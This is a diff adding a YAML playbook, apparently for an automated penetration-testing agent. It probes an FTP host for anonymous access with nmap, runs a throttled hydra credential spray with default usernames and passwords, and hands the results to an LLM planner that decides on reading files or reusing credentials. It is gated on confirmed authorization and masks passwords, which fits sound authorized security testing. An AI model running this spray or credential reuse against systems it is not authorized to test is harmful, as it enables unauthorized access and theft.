@@ -1,0 +1,60 @@
+id: ftp-anonymous-spray
+match:
+  goal_type: [exploit, enum]
+  asset_type: [service, ip]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Anonymous-access and bounded credential spray against authorized FTP {host}:{port}: nmap ftp-anon proves anonymous read where the server permits it, then hydra tries a small built-in user/password list with two tasks and a fixed inter-attempt delay. Only host/login pairs are printed; any password hydra echoes is masked before it reaches the activity log. Missing tools skip cleanly, no shell is interactive, and the final handoff decides follow-up."
+noise: 4
+entry: none
+produces: [creds]
+reversible: true
+steps:
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        missing=""
+        for t in nmap hydra; do
+          command -v "$t" >/dev/null 2>&1 || missing="$missing $t"
+        done
+        if [ -n "$missing" ]; then echo "skip=ftp-anonymous-spray missing=${missing# }"; exit 0; fi
+        echo "guard=ftp-anonymous-spray tools=nmap,hydra"
+    needs_llm: false
+    timeout_seconds: 10
+    continue_on_error: false
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        command -v nmap >/dev/null 2>&1 || { echo "skip=ftp-anonymous-spray missing=nmap"; exit 0; }
+        timeout 90 nmap -Pn -p {port} --script ftp-anon --script-timeout 45s {host} 2>&1 \
+          | sed -n '1,40p' || echo "ftp_anon_probe=failed"
+    needs_llm: false
+    timeout_seconds: 110
+    continue_on_error: true
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        command -v hydra >/dev/null 2>&1 || { echo "skip=ftp-anonymous-spray missing=hydra"; exit 0; }
+        u=/tmp/forge-ftp-users-{task_id}.txt
+        p=/tmp/forge-ftp-pass-{task_id}.txt
+        o=/tmp/forge-ftp-spray-{task_id}.log
+        trap 'rm -f "$u" "$p" "$o"' EXIT
+        printf '%s\n' anonymous ftp user admin > "$u"
+        printf '%s\n' anonymous ftp password admin 123456 > "$p"
+        timeout 240 hydra -L "$u" -P "$p" -t 2 -W 3 -f -s {port} -o "$o" {host} ftp >/dev/null 2>&1 || true
+        hits=$(grep -c 'host:' "$o" 2>/dev/null || true)
+        echo "ftp_spray_hits=${hits:-0}"
+        sed -n 's/.*login: \([^ ]*\).*/ftp_login=\1/p' "$o" 2>/dev/null | head -20
+    needs_llm: false
+    timeout_seconds: 260
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Decide whether the anonymous FTP access or the masked login hits for {host}:{port} justify reading files, attempting reuse, or recording a finding. Only hosts and logins were printed; any password hydra echoed was masked.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
